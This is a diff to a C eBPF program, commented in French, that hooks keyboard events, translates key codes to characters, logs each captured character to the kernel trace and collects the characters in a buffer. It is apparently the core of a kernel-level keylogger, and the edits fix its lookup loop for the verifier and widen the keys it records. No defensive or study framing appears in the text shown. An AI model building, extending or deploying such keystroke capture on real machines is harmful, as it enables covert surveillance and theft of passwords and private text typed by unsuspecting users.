@@ -120,11 +120,17 @@ static __inline void display_buffer(struct pt_regs *ctx, struct msg_buffer *msg_
 }
 // Fonction qui traduit un Linux Key Code en code ASCII
 static char translate_linux_key_code(unsigned int code, int is_uppercase) {
-    #pragma unroll
-    for (int i = 0; i < sizeof(key_map) / sizeof(key_map[0]); i++) {
-        bpf_printk("key_map[%d].code = %d", i, key_map[i].code);
+    #pragma unroll 50
+    for (int i = 0; i < 50; i++) {
+        if (i >= sizeof(key_map) / sizeof(key_map[0])) {
+            break;
+        }
+
         if (key_map[i].code == code){
-            return is_uppercase ? key_map[i].shifted : key_map[i].normal;
+            char result = is_uppercase ? key_map[i].shifted : key_map[i].normal;
+            
+            bpf_printk("Translated key %d to a char %c", code,result);
+            return result;
         }
     }
     return 0; // Si pas trouvé ou character pas prit en compte
@@ -134,6 +140,7 @@ static char translate_linux_key_code(unsigned int code, int is_uppercase) {
 static __always_inline int handle_key_event(struct pt_regs *ctx, struct msg_buffer *msg_buf, int key, int *capslock, int *shift) {
     // Si Capslock ou Shift est activé, on convertit la lettre en majuscule
     int is_uppercase = (*capslock || *shift);
+    char c = 0;
     bpf_printk("Key event captured: key=%d\n", key);
     switch (key) {
         // Gestion des caractères alphabétiques (majuscule ou minuscule)
@@ -148,14 +155,14 @@ static __always_inline int handle_key_event(struct pt_regs *ctx, struct msg_buff
         */
         // Gestion des chiffres et symboles spéciaux
         case KEY_A ... KEY_Z:
-        case KEY_1 ... KEY_9:
+        case KEY_1 ... KEY_0:
         case KEY_COMMA:
         case KEY_DOT:
         case KEY_MINUS:
         case KEY_EQUAL:
         case KEY_SPACE:
             //add_to_buffer(msg_buf, key);
-            char c = translate_linux_key_code(key, is_uppercase);
+            c = translate_linux_key_code(key, is_uppercase);
             //bpf_printk("Key translation: key=%d - char=%c\n", key, c);
             if (c != 0) {
                 add_to_buffer(msg_buf, c);
